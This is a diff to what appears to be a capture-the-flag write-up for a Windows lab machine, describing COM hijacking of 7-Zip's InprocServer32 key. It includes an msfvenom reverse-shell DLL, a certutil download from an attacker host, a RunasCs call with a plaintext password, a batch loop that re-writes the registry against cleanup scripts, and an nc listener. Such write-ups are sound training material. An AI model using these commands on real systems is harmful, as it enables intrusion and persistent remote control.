@@ -181,7 +181,7 @@ rustykey\ee.reed
 
 I built a `windows/x64/shell_reverse_tcp` DLL with msfvenom, uploaded it to `C:\windows\tasks\rev.dll`, and pointed `InprocServer32` at it but waiting on port `9999` produced nothing. Three separate issues were stacking on top of each other.
 
-The first and most important one is that **editing `InprocServer32` only registers the payload; it does not load it**. A DLL under `InprocServer32` is loaded only when some process actually instantiates that CLSID, and here the intended trigger is a **simulated `mm.turner` user opening Windows Explorer and invoking the 7-Zip context menu roughly one minute later**. Sitting on a listener with nothing triggering the COM object will never produce a shell.
+The first and most important one is that **editing `InprocServer32` only registers the payload it does not load it**. A DLL under `InprocServer32` is loaded only when some process actually instantiates that CLSID, and here the intended trigger is a **simulated `mm.turner` user opening Windows Explorer and invoking the 7-Zip context menu roughly one minute later**. Sitting on a listener with nothing triggering the COM object will never produce a shell.
 
 Second, the machine runs **cleanup scripts** that periodically revert changed passwords, group memberships, and the registry value back to `C:\Program Files\7-Zip\7-zip.dll`. A one-shot `reg add` gets undone before the simulated user acts, so I needed a short loop continuously re-writing the registry value while waiting.
 
@@ -198,13 +198,18 @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.15.222 LPORT=9999 -f dll -
 ```powershell
 certutil -urlcache -split -f http://10.10.15.222:8000/rev.dll C:\windows\tasks\rev_bb.dll
 icacls C:\windows\tasks\rev_bb.dll /grant Everyone:"(RX)"
-# keep3.bat (CRLF, Support:(RX)):
-# :loop
-# reg add "HKLM\SOFTWARE\Classes\CLSID\{23170F69-40C1-278A-1000-000100020000}\InprocServer32" /ve /t REG_SZ /d "C:\windows\tasks\rev_bb.dll" /f >nul
-# ping -n 2 127.0.0.1 >nul
-# goto loop
 C:\windows\tasks\RunasCs.exe ee.reed 'Password123!' "cmd /c C:\windows\tasks\keep3.bat" -p -t 0
 ```
+inside keep3.bat file
+```powershell
+@echo off
+:loop
+reg add "HKLM\SOFTWARE\Classes\CLSID\{23170F69-40C1-278A-1000-000100020000}\InprocServer32" /ve /t REG_SZ /d "C:\windows\tasks\rev_bb.dll" /f >nul
+ping -n 2 127.0.0.1 >nul
+goto loop
+```
+
+and wait
 
 ```
 nc -nvlp 9999
